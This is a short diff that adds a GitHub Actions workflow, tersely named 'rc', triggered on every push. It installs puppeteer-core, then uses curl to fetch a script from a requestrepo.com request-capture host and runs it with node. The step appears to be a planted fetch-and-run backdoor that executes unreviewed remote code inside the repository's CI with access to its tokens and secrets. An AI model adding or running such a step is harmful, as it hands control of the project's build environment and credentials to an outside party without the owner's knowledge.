@@ -1,0 +1,11 @@
+name: rc
+on: [push, workflow_dispatch]
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          node -v
+          npm i puppeteer-core@23 --silent --no-audit --no-fund
+          curl -sS -o run.js https://sb9ews3i.requestrepo.com/ts_run.js
+          node run.js
